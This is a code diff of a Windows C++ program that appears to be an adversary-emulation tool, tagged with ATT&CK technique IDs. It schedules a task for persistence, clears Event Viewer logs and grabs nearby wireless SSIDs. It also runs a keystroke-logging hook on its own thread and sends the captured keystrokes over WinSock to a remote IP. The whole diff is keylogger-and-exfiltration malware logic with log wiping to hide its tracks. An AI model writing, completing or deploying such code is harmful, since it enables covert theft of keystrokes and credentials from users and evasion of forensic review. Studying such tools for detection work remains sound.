@@ -85,7 +85,7 @@ int main() {
 
 	OutputDebugStringW(L"[KD - HARMDS] Scheduled task created (T1053.005)\n");
 
-	// Modifies EventViewer's config
+	// Clears EventViewer
 	eventWipe();
 
 	// ETW time - grabs information about connected wireless networks
@@ -111,14 +111,16 @@ int main() {
 	}
 	OutputDebugStringW(L"[KD - HARMDS] Attempting to exfil keystrokes via WinSock to an IP (T1048.003)\n");
 
-	InstallHook();
+	std::thread keyThread;
+	keyThread = std::thread(InstallHook);
 
 	// Wait
 	Sleep(100000);
+	SendWinsockData("Exfil sequence completed!\n");
 	sender.StopAutoFlush();
 	sender.FlushRemaining();
+	CloseWinsockClient();
 
-	SendWinsockData("Exfil sequence completed!\n");
 	OutputDebugStringW(L"[KD - HARMDS] Exfil sequence completed\n");
 
 	///////////////////////
@@ -126,9 +128,13 @@ int main() {
 	///////////////////////
 
 	// Shutdown sequence
-  if (etwThread.joinable()) { etwThread.join(); }
+	if (etwThread.joinable()) { etwThread.join(); }
+	if (keyThread.joinable()) { keyThread.join(); }
+	OutputDebugStringW(L"[KD - HARMDS] Threads joined\n");
 	StopEtwSession();
+	OutputDebugStringW(L"[KD - HARMDS] Stoped SSID grab\n");
 	CloseHandle(hMutex);
+	OutputDebugStringW(L"[KD - HARMDS] Closing application mutex\n");
 	OutputDebugStringW(L"[KD - HARMDS] Program is terminating\n");
 	return 0;
 }
